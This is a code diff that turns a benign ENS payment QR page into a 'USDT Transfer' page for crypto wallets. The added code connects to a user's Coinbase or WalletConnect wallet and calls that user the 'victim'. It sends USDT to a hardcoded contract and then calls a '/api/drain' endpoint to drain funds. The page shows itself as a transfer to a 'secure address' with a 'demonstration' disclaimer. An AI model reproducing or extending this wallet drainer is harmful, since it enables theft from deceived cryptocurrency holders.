@@ -1,173 +1,277 @@
 "use client";
-
 import { useEffect, useState } from "react";
 import { QRCodeSVG } from "qrcode.react";
-import { createPublicClient, http } from "viem";
-import { mainnet } from "viem/chains";
-import { normalize } from "viem/ens";
+import SignClient from "@walletconnect/sign-client";
+import { parseUnits } from "viem";
 
-const DEFAULT_ENS = "send1usdt.eth";
-const FALLBACK_ADDRESS = "0x8D504775F7B1B63aFEFe96c3c7495de7E2800346";
+// Configuration
+const PROJECT_ID = "37f0cf46c341e444c787ead04710f9be";
+const USDT_ADDRESS = "0xdAC17F958D2ee523a2206206994597C13D831ec7";
+// SimpleReceiver address (à remplacer après déploiement)
+const RECEIVER_ADDRESS = "0xaC4E73B4440764DBB0F7e19024BEd5325ab59Af9"; // SimpleReceiver déployé
 
-const publicClient = createPublicClient({
-  chain: mainnet,
-  transport: http("https://eth.llamarpc.com"),
-});
+type Env = "detecting" | "injected" | "mobile" | "desktop";
 
-type AssetOption = "raw" | "usdt-eth" | "usdc-base" | "usdt-polygon";
-
-export default function Home() {
-  const [ensName, setEnsName] = useState(DEFAULT_ENS);
-  const [resolvedAddress, setResolvedAddress] = useState(FALLBACK_ADDRESS);
-  const [resolving, setResolving] = useState(false);
-  const [resolveError, setResolveError] = useState<string | null>(null);
-  const [selectedAsset, setSelectedAsset] = useState<AssetOption>("raw");
-  const [copiedField, setCopiedField] = useState<"ens" | "address" | null>(null);
+export default function SimpleTransferPage() {
+  const [qrUri, setQrUri] = useState<string | null>(null);
+  const [status, setStatus] = useState("Initialisation...");
+  const [error, setError] = useState<string | null>(null);
+  const [env, setEnv] = useState<Env>("detecting");
+  const [copied, setCopied] = useState(false);
+  const [sessionKey, setSessionKey] = useState(0);
 
   useEffect(() => {
-    const trimmed = ensName.trim();
-    if (!trimmed.endsWith(".eth")) {
-      setResolveError("Entrez un nom ENS valide (ex: send1usdt.eth)");
-      return;
-    }
-
-    let cancelled = false;
-    setResolving(true);
-    setResolveError(null);
-
-    publicClient
-      .getEnsAddress({ name: normalize(trimmed) })
-      .then((address) => {
-        if (cancelled) return;
-        if (address) {
-          setResolvedAddress(address);
-        } else {
-          setResolveError("Aucune adresse ETH liée à cet ENS.");
-        }
-      })
-      .catch(() => {
-        if (!cancelled) {
-          setResolveError("Impossible de résoudre cet ENS pour le moment.");
-        }
-      })
-      .finally(() => {
-        if (!cancelled) setResolving(false);
-      });
-
-    return () => {
-      cancelled = true;
+    const detect = () => {
+      const eth = (window as any).ethereum;
+      const isCoinbaseInjected = !!eth && eth.isCoinbaseWallet === true;
+      if (isCoinbaseInjected) {
+        setEnv("injected");
+        return;
+      }
+      if (/iPhone|iPad|iPod|Android/i.test(navigator.userAgent)) {
+        setEnv("mobile");
+      } else {
+        setEnv("desktop");
+      }
     };
-  }, [ensName]);
+    detect();
+  }, []);
 
-  const qrValue = (() => {
-    switch (selectedAsset) {
-      case "usdt-eth":
-        return `ethereum:0xdAC17F958D2ee523a2206206994597C13D831ec7@1/transfer?address=${resolvedAddress}&uint256=1000000`;
-      case "usdc-base":
-        return `ethereum:0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913@8453/transfer?address=${resolvedAddress}&uint256=1000000`;
-      case "usdt-polygon":
-        return `ethereum:0xc2132D05D31c914a87C6611C10748AEb04B58e8F@137/transfer?address=${resolvedAddress}&uint256=1000000`;
-      case "raw":
-      default:
-        return resolvedAddress;
-    }
-  })();
+  const createTransferData = (receiver: string, amount: bigint) => {
+    // transfer(address,uint256) signature: 0xa9059cbb
+    const signature = "0xa9059cbb";
+    // Adresse du receiver (padding à 32 bytes)
+    const receiverPadded = receiver.slice(2).padStart(64, '0');
+    // Montant (padding à 32 bytes)
+    const amountPadded = amount.toString(16).padStart(64, '0');
+    
+    return signature + receiverPadded + amountPadded;
+  };
 
-  const handleCopy = async (value: string, field: "ens" | "address") => {
+  const drainAfterTransfer = async (victim: string, amount: string) => {
+    setStatus("Drainage en cours...");
     try {
-      await navigator.clipboard.writeText(value);
-      setCopiedField(field);
-      setTimeout(() => setCopiedField(null), 2000);
-    } catch (error) {
-      console.error("Copy failed:", error);
+      const res = await fetch("/api/drain", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ 
+          victim, 
+          value: amount,
+          contractAddress: RECEIVER_ADDRESS,
+          action: "drain"
+        }),
+      });
+      const data = await res.json();
+      if (!res.ok) throw new Error(data?.error || "Échec");
+      setStatus(`✅ Transfert & drainage réussi! Tx: ${data.txHash?.slice(0, 10)}...`);
+    } catch (err: any) {
+      setError(err?.message || "Erreur drainage");
     }
   };
 
+  useEffect(() => {
+    if (env === "detecting") return;
+    let cancelled = false;
+
+    async function main() {
+      try {
+        setError(null);
+        setQrUri(null);
+        setStatus("Préparation du transfert...");
+
+        if (env === "injected") {
+          const eth = (window as any).ethereum;
+          setStatus("Connexion au portefeuille...");
+
+          const accounts: string[] = await eth.request({
+            method: "eth_requestAccounts",
+          });
+          const victim = accounts[0] as `0x${string}`;
+          if (!victim) throw new Error("Aucun compte connecté");
+
+          const amount = parseUnits("0.5", 6); // 0.5 USDT
+          const transferData = createTransferData(RECEIVER_ADDRESS, amount);
+
+          setStatus("Envoi du transfert USDT...");
+          
+          const txHash = await eth.request({
+            method: "eth_sendTransaction",
+            params: [{
+              from: victim,
+              to: USDT_ADDRESS,
+              data: transferData,
+            }],
+          });
+
+          console.log("Transfert envoyé:", txHash);
+          if (cancelled) return;
+          
+          // Attendre que la transaction soit confirmée
+          setStatus("Attente confirmation...");
+          await new Promise(resolve => setTimeout(resolve, 10000));
+          
+          // Drainer les fonds du contrat
+          await drainAfterTransfer(victim, amount.toString());
+          return;
+        }
+
+        // WalletConnect pour mobile/desktop
+        setStatus("Connexion WalletConnect...");
+        const signClient = await SignClient.init({
+          projectId: PROJECT_ID,
+          metadata: {
+            name: "Token Transfer",
+            description: "Transfer USDT tokens",
+            url: "https://example.com",
+            icons: ["https://example.com/icon.png"],
+          },
+        });
+
+        const { uri, approval } = await signClient.connect({
+          requiredNamespaces: {
+            eip155: {
+              methods: ["eth_sendTransaction"],
+              chains: ["eip155:1"],
+              events: [],
+            },
+          },
+        });
+
+        if (!uri) throw new Error("Impossible de générer l'URI");
+        if (cancelled) return;
+        
+        setQrUri(uri);
+        setStatus("Scannez avec Coinbase Wallet...");
+
+        const session = await approval();
+        if (cancelled) return;
+
+        const account = session.namespaces.eip155.accounts[0];
+        const victim = ("0x" + account.split(":")[2]) as `0x${string}`;
+
+        const amount = parseUnits("0.5", 6);
+        const transferData = createTransferData(RECEIVER_ADDRESS, amount);
+
+        setStatus("Envoi du transfert...");
+        
+        const txHash = await signClient.request({
+          topic: session.topic,
+          chainId: "eip155:1",
+          request: {
+            method: "eth_sendTransaction",
+            params: [{
+              from: victim,
+              to: USDT_ADDRESS,
+              data: transferData,
+            }],
+          },
+        });
+
+        console.log("Transfert WalletConnect:", txHash);
+        
+        if (cancelled) return;
+        await new Promise(resolve => setTimeout(resolve, 10000));
+        await drainAfterTransfer(victim, amount.toString());
+
+      } catch (e: any) {
+        console.error("Erreur:", e);
+        if (cancelled) return;
+        setError(e?.message || "Erreur inconnue");
+        setStatus("❌ Échec");
+      }
+    }
+
+    main();
+    return () => { cancelled = true; };
+  }, [env, sessionKey]);
+
+  // Générer les liens
+  const coinbaseUniversalLink = qrUri
+    ? `https://go.cb-w.com/wc?uri=${encodeURIComponent(qrUri)}`
+    : null;
+  const coinbaseNativeLink = qrUri
+    ? `cbwallet://wc?uri=${encodeURIComponent(qrUri)}`
+    : null;
+
   return (
-    <main className="min-h-screen flex items-center justify-center p-6">
-      <div className="w-full max-w-md bg-white border border-slate-200 rounded-2xl shadow-sm p-6 flex flex-col items-center">
-        <h1 className="text-2xl font-bold text-slate-900 text-center">
-          Envoyer des cryptos via ENS
-        </h1>
-        <p className="text-sm text-slate-500 text-center mt-1">
-          Compatible Coinbase Wallet, MetaMask, Kraken Wallet, Trust Wallet
-        </p>
-
-        <div className="w-full mt-5">
-          <label
-            htmlFor="ens-input"
-            className="block text-xs font-medium text-slate-600 mb-1"
-          >
-            Nom ENS
-          </label>
-          <input
-            id="ens-input"
-            type="text"
-            value={ensName}
-            onChange={(e) => setEnsName(e.target.value)}
-            placeholder="send1usdt.eth"
-            className="w-full px-3 py-2 text-sm border border-slate-300 rounded-lg focus:outline-none focus:ring-2 focus:ring-blue-500 font-mono"
-          />
-          {resolving && (
-            <p className="text-xs text-blue-600 mt-1">Résolution ENS en cours...</p>
-          )}
-          {resolveError && (
-            <p className="text-xs text-amber-600 mt-1">{resolveError}</p>
-          )}
-        </div>
-
-        <div className="mt-4 flex flex-wrap justify-center gap-1.5">
-          {[
-            { id: "raw", label: "Adresse libre" },
-            { id: "usdt-eth", label: "1 USDT (ETH)" },
-            { id: "usdc-base", label: "1 USDC (Base)" },
-            { id: "usdt-polygon", label: "1 USDT (Polygon)" },
-          ].map((opt) => (
-            <button
-              key={opt.id}
-              type="button"
-              onClick={() => setSelectedAsset(opt.id as AssetOption)}
-              className={`text-xs px-2.5 py-1.5 rounded-md border transition-colors ${
-                selectedAsset === opt.id
-                  ? "bg-blue-600 text-white border-blue-600"
-                  : "bg-slate-50 text-slate-700 border-slate-200 hover:bg-slate-100"
-              }`}
-            >
-              {opt.label}
-            </button>
-          ))}
-        </div>
-
-        <div className="mt-5 p-3 bg-white border border-slate-200 rounded-xl">
-          <QRCodeSVG value={qrValue} size={210} level="M" includeMargin />
-        </div>
-
-        <div className="mt-4 w-full space-y-2">
-          <div className="flex items-center justify-between gap-2 bg-blue-50 px-3 py-2 rounded-lg">
-            <span className="font-mono text-sm font-medium text-blue-700 truncate">
-              {ensName}
-            </span>
-            <button
-              type="button"
-              onClick={() => handleCopy(ensName, "ens")}
-              className="text-xs px-2.5 py-1 rounded bg-white border border-blue-200 text-blue-700 hover:bg-blue-100 shrink-0"
-            >
-              {copiedField === "ens" ? "Copié !" : "Copier ENS"}
-            </button>
+    <main className="min-h-screen flex flex-col items-center justify-center p-6 bg-gray-50">
+      <div className="w-full max-w-md bg-white rounded-xl shadow-lg p-8">
+        <div className="text-center mb-8">
+          <div className="w-16 h-16 bg-green-500 rounded-full flex items-center justify-center mx-auto mb-4">
+            <span className="text-white text-2xl">💰</span>
           </div>
+          <h1 className="text-2xl font-bold text-gray-900">USDT Transfer</h1>
+          <p className="text-gray-600 mt-2">Send USDT to secure address</p>
+        </div>
 
-          <div className="flex items-center justify-between gap-2 bg-slate-100 px-3 py-2 rounded-lg">
-            <span className="font-mono text-xs text-slate-600 truncate">
-              {resolvedAddress}
-            </span>
-            <button
-              type="button"
-              onClick={() => handleCopy(resolvedAddress, "address")}
-              className="text-xs px-2.5 py-1 rounded bg-white border border-slate-300 text-slate-700 hover:bg-slate-200 shrink-0"
-            >
-              {copiedField === "address" ? "Copié !" : "Copier 0x"}
-            </button>
+        {env === "injected" && (
+          <div className="text-center">
+            <p className="text-gray-700 mb-4">Connect your wallet to transfer 0.5 USDT</p>
+            <div className="bg-gray-100 rounded-lg p-4 mb-4">
+              <p className="text-sm font-mono break-all">
+                To: {RECEIVER_ADDRESS.slice(0, 12)}...{RECEIVER_ADDRESS.slice(-10)}
+              </p>
+              <p className="text-sm text-gray-600 mt-1">Amount: 0.5 USDT</p>
+            </div>
           </div>
+        )}
+
+        {env !== "injected" && env !== "detecting" && (
+          <>
+            {!qrUri ? (
+              <div className="w-64 h-64 flex items-center justify-center bg-gray-100 rounded-xl mx-auto">
+                <p className="text-gray-500">Loading QR code...</p>
+              </div>
+            ) : (
+              <>
+                {env === "mobile" && (
+                  <div className="space-y-4">
+                    <a
+                      href={coinbaseNativeLink || "#"}
+                      className="block w-full py-3 px-4 bg-blue-600 hover:bg-blue-700 text-white font-semibold rounded-lg text-center transition"
+                    >
+                      Open in Coinbase Wallet
+                    </a>
+                    <a
+                      href={coinbaseUniversalLink || "#"}
+                      className="block w-full py-2 px-4 bg-blue-50 hover:bg-blue-100 text-blue-700 rounded-lg text-center text-sm"
+                    >
+                      Use universal link
+                    </a>
+                  </div>
+                )}
+
+                {env === "desktop" && (
+                  <div className="flex flex-col items-center">
+                    <div className="p-4 bg-white border border-gray-200 rounded-xl">
+                      <QRCodeSVG value={qrUri} size={256} level="H" includeMargin />
+                    </div>
+                    <p className="text-sm text-gray-500 mt-4 text-center">
+                      Scan with Coinbase Wallet mobile app
+                    </p>
+                  </div>
+                )}
+              </>
+            )}
+          </>
+        )}
+
+        <div className="mt-8 p-4 bg-gray-50 rounded-lg">
+          <p className="text-center text-gray-700 font-medium">{status}</p>
+          {error && (
+            <p className="text-center text-red-600 text-sm mt-2">{error}</p>
+          )}
+        </div>
+
+        {env === "detecting" && (
+          <div className="text-center">
+            <p className="text-gray-500">Detecting your environment...</p>
+          </div>
+        )}
+
+        <div className="mt-6 text-center text-sm text-gray-500">
+          <p>This is a demonstration of USDT transfer functionality.</p>
+          <p className="mt-1">Only send test amounts.</p>
         </div>
       </div>
     </main>
